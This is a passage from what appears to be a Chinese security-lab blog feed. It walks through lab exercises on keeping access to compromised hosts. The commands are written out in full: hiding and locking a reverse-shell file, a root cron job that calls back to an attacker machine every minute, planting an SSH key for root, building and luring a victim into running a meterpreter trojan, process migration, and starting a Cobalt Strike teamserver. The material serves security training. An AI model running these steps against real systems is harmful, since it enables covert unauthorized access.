+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-33022070e9f3.webp">
+        <img src="/images/security/sec-33022070e9f3.webp"
+             alt="Linux 权限维持：3.隐藏文件和锁定文件 配图 19"
+             
+             loading="lazy" decoding="async" width="549" height="198"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，mv命令将shell文件重命名为【.shell】文件，当使用【ls|grep shell】命令时可发现无法看到shell文件，现已隐藏shell文件，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mv shell .shell
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-86dfd5637c4f.webp">
+        <img src="/images/security/sec-86dfd5637c4f.webp"
+             alt="Linux 权限维持：3.隐藏文件和锁定文件 配图 20"
+             
+             loading="lazy" decoding="async" width="532" height="207"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，chattr命令锁定shell，尝试使用rm命令删除文件，可发现shell文件无法删除，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">chattr +i .shell
+</span></span><span class="line"><span class="cl">rm -rf .shell
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-867a1b8b7fe7.webp">
+        <img src="/images/security/sec-867a1b8b7fe7.webp"
+             alt="Linux 权限维持：3.隐藏文件和锁定文件 配图 21"
+             
+             loading="lazy" decoding="async" width="802" height="90"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：以下为chattr命令参数详解：
+a=让文件或目录仅供附加用途。
+b=不更新文件或目录的最后存取时间。
+c=将文件或目录压缩后存放。
+d=将文件或目录排除在倾倒操作之外。
+i=不得任意更动文件或目录。
+s=保密性删除文件或目录。
+S=即时更新文件或目录。
+u=预防意外删除。</p>
+</blockquote>
+<h3 id="4添加计划任务">4.添加计划任务</h3><p>输入以下命令并按下回车键，使用vi命令创建并编辑<code>/etc/crontab</code>计划任务，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/crontab
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-83748d673b1d.webp">
+        <img src="/images/security/sec-83748d673b1d.webp"
+             alt="Linux 权限维持：4.添加计划任务 配图 22"
+             
+             loading="lazy" decoding="async" width="517" height="34"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按下回车键，按【i】键启用编辑模式，在文件末尾处并输入以下内容，使每1分钟执行<code>.shell</code>一次，即每一分钟反向连接TCP发送请求到攻击机1-Kali linux，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">*/1 * * * *  root /bin/.shell
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5b9e2cc48884.webp">
+        <img src="/images/security/sec-5b9e2cc48884.webp"
+             alt="Linux 权限维持：4.添加计划任务 配图 23"
+             
+             loading="lazy" decoding="async" width="1222" height="579"/>
+    </a>
+</div>
+</p>
+<p>编辑完成后，按下【Esc】键，退出编辑模式，输入 【:wq!】 命令并按下回车键，保存并退出文件编辑模式，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-924549c78d96.webp">
+        <img src="/images/security/sec-924549c78d96.webp"
+             alt="Linux 权限维持：4.添加计划任务 配图 24"
+             
+             loading="lazy" decoding="async" width="117" height="73"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按下回车键，生效计划任务，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">crontab /etc/crontab
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-361cc8a6203d.webp">
+        <img src="/images/security/sec-361cc8a6203d.webp"
+             alt="Linux 权限维持：4.添加计划任务 配图 25"
+             
+             loading="lazy" decoding="async" width="579" height="37"/>
+    </a>
+</div>
+</p>
+<p>回到Metasplioit控制界面，等待一分钟左右时间，返回一个session会话， 如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4c42e7caca5b.webp">
+        <img src="/images/security/sec-4c42e7caca5b.webp"
+             alt="Linux 权限维持：4.添加计划任务 配图 26"
+             
+             loading="lazy" decoding="async" width="1429" height="154"/>
+    </a>
+</div>
+</p>
+<h3 id="5添加root用户免密钥登录">5.添加root用户免密钥登录</h3><p>新建终端并输入ssh-keygen命令并一直按回车，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-57def7234589.webp">
+        <img src="/images/security/sec-57def7234589.webp"
+             alt="Linux 权限维持：5.添加root用户免密钥登录 配图 27"
+             
+             loading="lazy" decoding="async" width="868" height="639"/>
+    </a>
+</div>
+</p>
+<p>切换回目标服务器终端窗口，并使用cat命令查看root/.ssh/id_rsa.pub文件内容，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4a755a24dfa0.webp">
+        <img src="/images/security/sec-4a755a24dfa0.webp"
+             alt="Linux 权限维持：5.添加root用户免密钥登录 配图 28"
+             
+             loading="lazy" decoding="async" width="1440" height="117"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令，在root用户目录下新建【.ssh】文件夹，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mkdir /root/.ssh
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-dd268ecaecd6.webp">
+        <img src="/images/security/sec-dd268ecaecd6.webp"
+             alt="Linux 权限维持：5.添加root用户免密钥登录 配图 29"
+             
+             loading="lazy" decoding="async" width="556" height="34"/>
+    </a>
+</div>
+</p>
+<p>使用scp命令上传本地的/root/.ssh/id_rsa.pub文件，上传至目标服务器的/root/.ssh/目录下，并以authorized_keys名称命名，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">scp /root/.ssh/id_rsa.pub test@202.1.10.57:~/.ssh/authorized_keys
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4a142582eb1f.webp">
+        <img src="/images/security/sec-4a142582eb1f.webp"
+             alt="Linux 权限维持：5.添加root用户免密钥登录 配图 30"
+             
+             loading="lazy" decoding="async" width="985" height="124"/>
+    </a>
+</div>
+</p>
+<p>切换回目标服务器终端窗口，并使用cat命令查看<code>/root/.ssh/authorized_keys</code>文件内容，即查看~/.ssh/authorized_keys文件，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7b14493b153f.webp">
+        <img src="/images/security/sec-7b14493b153f.webp"
+             alt="Linux 权限维持：5.添加root用户免密钥登录 配图 31"
+             
+             loading="lazy" decoding="async" width="1215" height="148"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令，对【.ssh】文件夹和【.ssh】文件夹的【authorized_keys】文件修复权限，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">chmod 600 ~/.ssh/authorized_keys
+</span></span><span class="line"><span class="cl">chmod 700 ~/.ssh
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b66910072826.webp">
+        <img src="/images/security/sec-b66910072826.webp"
+             alt="Linux 权限维持：5.添加root用户免密钥登录 配图 32"
+             
+             loading="lazy" decoding="async" width="723" height="60"/>
+    </a>
+</div>
+</p>
+<p>新建终端输入以下命令并按下回车，远程连接目标服务器的SSH，202.1.10.57服务器ssh用户名为【root】，密码不需要输入，即可免密钥登录，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh root@202.1.10.57
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8ee018ed3cb4.webp">
+        <img src="/images/security/sec-8ee018ed3cb4.webp"
+             alt="Linux 权限维持：5.添加root用户免密钥登录 配图 33"
+             
+             loading="lazy" decoding="async" width="772" height="153"/>
+    </a>
+</div>
+</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述操作，使用Metasplolit生成反向Tcp连接的Linux可执行文件，分别对该文件进行伪造时间戳、隐藏文件、锁定文件和计划任务添加，同时添加root用户免密钥登录，了解并掌握Linux权限维持技术，符合实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>使用 Metasploit 维持权限</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8metasploit%E7%BB%B4%E6%8C%81%E6%9D%83%E9%99%90/</link>
+      <pubDate>Sun, 08 Mar 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8metasploit%E7%BB%B4%E6%8C%81%E6%9D%83%E9%99%90/</guid>
+      <description>通过学习Metasploit工具实现利用Metasploit维持权限。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过学习Metasploit工具实现利用Metasploit维持权限。</p>
+<h2 id="知识点">【知识点】</h2><p>Metasploit。</p>
+<h2 id="实验原理">【实验原理】</h2><p>Metasploit框架是一套针对远程主机进行开发和执行“exploit代码”的工具。在网络安全的行业内可谓是人人皆知，在免杀方面与Cobalt Strike相差无几。本实验主要以msfvenom为主通过其经典的免杀方式进行介绍，msfvenom是msfpayload和msfencode的结合体，可利用msfvenom生成木马程序，并在目标机上执行，在本地监听上线。
+Metasploit自带的后门有两种方式启动，一种是通过启动项启动（persistence），另一种是通过服务启动（metsvc）。另外还可以通过persistence_exe自定义后门文件。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端： kali2020主机<em>1台、windows2008主机</em>1台。</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>Metasploit</p>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c7270b46d946.webp">
+        <img src="/images/security/sec-c7270b46d946.webp"
+             alt="使用 Metasploit 维持权限：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="522" height="182"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>使用Metasploit进程注入维持权限。</li>
+<li>使用Metasploit通过AutoRunScript维持权限。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-使用metasploit进程注入维持权限">1. 使用Metasploit进程注入维持权限</h3><h4 id="1-登录拓扑图左侧的攻击端主机用户名密码rootcom1234右击桌面空白处单击快捷菜单中open-terminal-here选项打开终端如图所示执行命令msfvenom--p-windowsmeterpreterreverse_tcp-lhost192168120-lport4444--f-exe--o-shellexe使用msfvenom生成shellexe木马文件如图所示">（1） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，单击快捷菜单中Open Terminal Here选项，打开终端，如图所示。执行命令msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.1.20 lport=4444 -f exe -o shell.exe，使用msfvenom生成shell.exe木马文件，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="使用 Metasploit 维持权限：（1） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右…"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-11b6f5705352.webp">
+        <img src="/images/security/sec-11b6f5705352.webp"
+             alt="使用 Metasploit 维持权限：（1） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右…"
+             
+             loading="lazy" decoding="async" width="1383" height="357"/>
+    </a>
+</div>
+</p>
+<h4 id="2-在木马程序的目录中使用python开启一个简单的web服务执行命令python--m-simplehttpserver-8080开启端口为8080的web服务如图所示">（2） 在木马程序的目录中，使用Python开启一个简单的web服务。执行命令python -m SimpleHTTPServer 8080，开启端口为8080的web服务，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-00e62b0d15d2.webp">
+        <img src="/images/security/sec-00e62b0d15d2.webp"
+             alt="使用 Metasploit 维持权限：（2） 在木马程序的目录中，使用Python开启一个简单的web服务。执行命令p…"
+             
+             loading="lazy" decoding="async" width="592" height="132"/>
+    </a>
+</div>
+</p>
+<h4 id="3-重新打开一个终端执行命令msfconsole进入msf控制台进行监听如图所示执行命令use-exploitmultihandler加载handler模块执行命令set-payload-windowsmeterpreterreverse_tcp设置payload执行命令show-options查看需要设置的参数如图所示需要设置攻击端的ip端口号">（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，进行监听，如图所示。执行命令use exploit/multi/handler，加载handler模块。执行命令set payload windows/meterpreter/reverse_tcp，设置payload。执行命令show options，查看需要设置的参数，如图所示，需要设置攻击端的IP、端口号。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-9094ebd9d694.webp">
+        <img src="/images/security/sec-9094ebd9d694.webp"
+             alt="使用 Metasploit 维持权限：（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，进行监…"
+             
+             loading="lazy" decoding="async" width="1308" height="979"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-185c40878765.webp">
+        <img src="/images/security/sec-185c40878765.webp"
+             alt="使用 Metasploit 维持权限：（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，进行监…"
+             
+             loading="lazy" decoding="async" width="1369" height="733"/>
+    </a>
+</div>
+</p>
+<h4 id="4-执行命令set-lhost-192168120set-lport-4444设置攻击端的ip地址与端口号再执行命令exploit或者run开始攻击如图所示">（4） 执行命令set lhost 192.168.1.20、set lport 4444，设置攻击端的IP地址与端口号。再执行命令exploit或者run，开始攻击，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-1a6aac61a4f2.webp">
+        <img src="/images/security/sec-1a6aac61a4f2.webp"
+             alt="使用 Metasploit 维持权限：（4） 执行命令set lhost 192.168.1.20、set lport…"
+             
+             loading="lazy" decoding="async" width="856" height="237"/>
+    </a>
+</div>
+</p>
+<h4 id="5-诱骗目标主机下载木马程序登录拓扑图右侧的目标主机用户名密码administratorcom1234双击桌面左侧的goole-chrome图标打开浏览器访问攻击端的web站点1921681208080单击shellexe将其下载至本地并运行如图所示">（5） 诱骗目标主机下载木马程序。登录拓扑图右侧的目标主机，用户名/密码：Administrator/com.1234。双击桌面左侧的Goole Chrome图标，打开浏览器访问攻击端的web站点192.168.1.20:8080，单击shell.exe，将其下载至本地并运行，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-79c68a617523.webp">
+        <img src="/images/security/sec-79c68a617523.webp"
+             alt="使用 Metasploit 维持权限：（5） 诱骗目标主机下载木马程序。登录拓扑图右侧的目标主机，用户名/密码：Adm…"
+             
+             loading="lazy" decoding="async" width="810" height="340"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-19e0ffb9bb58.webp">
+        <img src="/images/security/sec-19e0ffb9bb58.webp"
+             alt="使用 Metasploit 维持权限：（5） 诱骗目标主机下载木马程序。登录拓扑图右侧的目标主机，用户名/密码：Adm…"
+             
+             loading="lazy" decoding="async" width="685" height="169"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e408b38b703c.webp">
+        <img src="/images/security/sec-e408b38b703c.webp"
+             alt="使用 Metasploit 维持权限：（5） 诱骗目标主机下载木马程序。登录拓扑图右侧的目标主机，用户名/密码：Adm…"
+             
+             loading="lazy" decoding="async" width="1339" height="628"/>
+    </a>
+</div>
+</p>
+<h4 id="6-返回攻击端看到shell反弹成功执行命令ifconfig查看确实为目标主机的ip如图所示">（6） 返回攻击端，看到shell反弹成功，执行命令ifconfig，查看确实为目标主机的IP，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-773cc92c8be2.webp">
+        <img src="/images/security/sec-773cc92c8be2.webp"
+             alt="使用 Metasploit 维持权限：（6） 返回攻击端，看到shell反弹成功，执行命令ifconfig，查看确实为…"
+             
+             loading="lazy" decoding="async" width="1440" height="967"/>
+    </a>
+</div>
+</p>
+<h4 id="7-刚获取的meterpreter-shell是极其脆弱和易受攻击的所以获得此shell后的第一步就是将其迁移把它与目标主机中一个稳定的进程绑定在一起而不需要对磁盘进行任何写入操作">（7） 刚获取的meterpreter shell是极其脆弱和易受攻击的，所以获得此shell后的第一步就是将其迁移，把它与目标主机中一个稳定的进程绑定在一起，而不需要对磁盘进行任何写入操作。</h4><h4 id="8-在获取的shell中执行命令ps查看目标主机正在运行的进程如图所示发现explorerexe进程与shellexe进程如图所示explorerexe进程是windows程序管理器进程用于管理windows图形壳非常稳定所以执行命令migrate-12721272为该程序对应的pid值不固定根据实际情况确定将shellexe进程手动迁移到explorerexe进程中如图所示">（8） 在获取的shell中执行命令ps，查看目标主机正在运行的进程，如图所示。发现explorer.exe进程与shell.exe进程，如图所示，explorer.exe进程是windows程序管理器进程，用于管理Windows图形壳，非常稳定。所以执行命令migrate 1272（1272为该程序对应的PID，值不固定，根据实际情况确定），将shell.exe进程手动迁移到explorer.exe进程中，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f610922c5bda.webp">
+        <img src="/images/security/sec-f610922c5bda.webp"
+             alt="使用 Metasploit 维持权限：（8） 在获取的shell中执行命令ps，查看目标主机正在运行的进程，如图所示…"
+             
+             loading="lazy" decoding="async" width="1440" height="540"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ec0fb8b567ba.webp">
+        <img src="/images/security/sec-ec0fb8b567ba.webp"
+             alt="使用 Metasploit 维持权限：（8） 在获取的shell中执行命令ps，查看目标主机正在运行的进程，如图所示…"
+             
+             loading="lazy" decoding="async" width="1440" height="501"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8af699bdb5a9.webp">
+        <img src="/images/security/sec-8af699bdb5a9.webp"
+             alt="使用 Metasploit 维持权限：（8） 在获取的shell中执行命令ps，查看目标主机正在运行的进程，如图所示…"
+             
+             loading="lazy" decoding="async" width="609" height="94"/>
+    </a>
+</div>
+</p>
+<h4 id="9-或者执行命令run-postwindowsmanagemigrate自行迁移进程执行命令getpid查看当前pid已变为644如图所示">（9） 或者执行命令run post/windows/manage/migrate，自行迁移进程。执行命令getpid，查看当前PID，已变为644，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2f8dcab970a3.webp">
+        <img src="/images/security/sec-2f8dcab970a3.webp"
+             alt="使用 Metasploit 维持权限：（9） 或者执行命令run post/windows/manage/migrat…"
+             
+             loading="lazy" decoding="async" width="721" height="274"/>
+    </a>
+</div>
+</p>
+<h3 id="2-使用metasploit通过autorunscript维持权限">2. 使用Metasploit通过AutoRunScript维持权限</h3><h4 id="1-为了更完整的做完以下实验需释放实验环境让实验环境重置首先依旧是获取meterpreter-shell但执行过程中有部分设置不一样此次是通过设置autorunscript直接自动迁移进程达到权限维持的效果">（1） 为了更完整的做完以下实验，需释放实验环境，让实验环境重置。首先依旧是获取meterpreter shell，但执行过程中有部分设置不一样，此次是通过设置AutoRunScript直接自动迁移进程，达到权限维持的效果。</h4><h4 id="2-登录攻击端打开终端执行命令msfvenom--p-windowsmeterpreterreverse_tcp-lhost192168120-lport4444--f-exe--o-shellexe生成shellexe木马文件再执行命令python--m-simplehttpserver-8080在木马所在的目录开启一个简单的web服务如图所示">（2） 登录攻击端，打开终端执行命令msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.1.20 lport=4444 -f exe -o shell.exe，生成shell.exe木马文件。再执行命令python -m SimpleHTTPServer 8080，在木马所在的目录开启一个简单的web服务，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-40d06b19b401.webp">
+        <img src="/images/security/sec-40d06b19b401.webp"
+             alt="使用 Metasploit 维持权限：（2） 登录攻击端，打开终端执行命令msfvenom -p windows/me…"
+             
+             loading="lazy" decoding="async" width="1440" height="479"/>
+    </a>
+</div>
+</p>
+<h4 id="3-重新打开一个终端执行命令msfconsole进入msf控制台如图所示依次执行命令use-exploitmultihandlerset-payload-windowsmeterpreterreverse_tcpset-lhost-192168120set-lport-4444设置攻击模块与参数再执行命令-set-autorunscript-migrate--n-explorerexe直接自动迁移shell程序进程设置完毕后执行命令run如图所示">（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，如图所示。依次执行命令use exploit/multi/handler、set payload windows/meterpreter/reverse_tcp、set lhost 192.168.1.20、set lport 4444，设置攻击模块与参数，再执行命令 set AutoRunScript migrate -n explorer.exe，直接自动迁移shell程序进程，设置完毕后执行命令run，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-441d7564cb36.webp">
+        <img src="/images/security/sec-441d7564cb36.webp"
+             alt="使用 Metasploit 维持权限：（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，如图所…"
+             
+             loading="lazy" decoding="async" width="1165" height="1126"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-170e092c3d5c.webp">
+        <img src="/images/security/sec-170e092c3d5c.webp"
+             alt="使用 Metasploit 维持权限：（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，如图所…"
+             
+             loading="lazy" decoding="async" width="1024" height="315"/>
+    </a>
+</div>
+</p>
+<h4 id="4-登录目标主机打开浏览器访问攻击端web站点1921681208080下载并运行shellexe程序如图所示返回攻击端可查看到终端中shell反弹成功并自动迁移进程如图所示">（4） 登录目标主机，打开浏览器，访问攻击端web站点192.168.1.20:8080，下载并运行shell.exe程序，如图所示。返回攻击端，可查看到终端中shell反弹成功，并自动迁移进程，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-feb5d2081136.webp">
+        <img src="/images/security/sec-feb5d2081136.webp"
+             alt="使用 Metasploit 维持权限：（4） 登录目标主机，打开浏览器，访问攻击端web站点192.168.1.20…"
+             
+             loading="lazy" decoding="async" width="514" height="1197"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6d2dedc6c2fa.webp">
+        <img src="/images/security/sec-6d2dedc6c2fa.webp"
+             alt="使用 Metasploit 维持权限：（4） 登录目标主机，打开浏览器，访问攻击端web站点192.168.1.20…"
+             
+             loading="lazy" decoding="async" width="1440" height="363"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>使用 Cobalt Strike 维持权限</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8cobalt-strik%E7%BB%B4%E6%8C%81%E6%9D%83%E9%99%90/</link>
+      <pubDate>Sun, 01 Mar 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8cobalt-strik%E7%BB%B4%E6%8C%81%E6%9D%83%E9%99%90/</guid>
+      <description>通过学习Cobalt Strike工具实现使用Cobalt Strike创建服务器维持权限。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过学习Cobalt Strike工具实现使用Cobalt Strike创建服务器维持权限。</p>
+<h2 id="知识点">【知识点】</h2><p>Cobalt Strike。</p>
+<h2 id="实验原理">【实验原理】</h2><p>Cobalt Strike是一款用于模拟红队攻击的软件，其目标是致力于缩小渗透测试工具和高级威胁恶意软件之间的差距。
+Cobalt Strike作为一款后渗透工具，可以完成侦查、鱼叉式钓鱼、浏览器代理等攻击。Cobalt Strike分为客户端与服务器两部分，服务器端被称之为Team Server，Team Server既是Beacon payload的控制器，也是Cobalt Strike提供社工功能的主机，Team Server还存储了Cobalt Strike收集的数据以及日志记录。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端：kali2020主机<em>1台、windows2008主机</em>1台、windows7主机*1台</li>
+<li>网络设备：交换机*1台</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>Cobalt Strike 3.1.4</p>
+<blockquote>
+<p>注：Cobalt Strike需学员自行上传，上传后相继完成解压缩操作。上传时需在CS服务器中上传Cobalt Strike服务端（Linux版本）；CS客户端中上传Cobalt Strike客户端（Windows版本）。</p>
+</blockquote>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fa4b9b2f785c.webp">
+        <img src="/images/security/sec-fa4b9b2f785c.webp"
+             alt="使用 Cobalt Strike 维持权限：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="795" height="428"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>获取shell。</li>
+<li>利用扩展脚本维持权限。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-使用cobalt-strike获取shell">1. 使用Cobalt Strike获取shell</h3><h4 id="1-登录拓扑图中cs服务器主机用户名密码rootcom1234右击桌面空白处选中open-terminal-here选项打开终端如图所示">（1） 登录拓扑图中CS服务器主机，用户名/密码：root/com.1234。右击桌面空白处，选中Open Terminal Here选项，打开终端，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="使用 Cobalt Strike 维持权限：（1） 登录拓扑图中CS服务器主机，用户名/密码：root/com.123…"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>（2） 打开主机终端后，对事先上传的Cobalt Strike压缩文件进行解压缩操作，例如可以使用tar cs_server.tar。完成解压缩后，切换路径至解压后Cobalt Strike目录中（此处路径以桌面下的cobaltstrike3.14目录为例），执行命令./teamserver 192.168.2.10 123456，启动CS服务器，如图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-109928b86efb.webp">
+        <img src="/images/security/sec-109928b86efb.webp"
+             alt="使用 Cobalt Strike 维持权限：（1） 登录拓扑图中CS服务器主机，用户名/密码：root/com.123…"
+             
+             loading="lazy" decoding="async" width="1072" height="313"/>
+    </a>
+</div>
+</p>
+<h4 id="3-登录拓扑图左侧下方的cs客户端主机用户名密码administratorcom1234进入所上传cs客户端文件夹下双击cobaltstrikebat程序出现的黑色弹窗不要关闭启动客户端如图所示进入connect对话框设置主机为192168210端口为默认50050用户名为随意输入这里输入neo密码为teamserver预设的密码123456设置完毕后单击连接按钮如图所示">（3） 登录拓扑图左侧下方的CS客户端主机，用户名/密码：administrator/com.1234。进入所上传cs客户端文件夹下，双击cobaltstrike.bat程序（出现的黑色弹窗不要关闭），启动客户端，如图所示。进入Connect对话框，设置主机为192.168.2.10，端口为默认50050，用户名为随意输入，这里输入neo，密码为teamserver预设的密码123456，设置完毕后单击【连接】按钮，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d0fa2c8f2c5e.webp">
+        <img src="/images/security/sec-d0fa2c8f2c5e.webp"
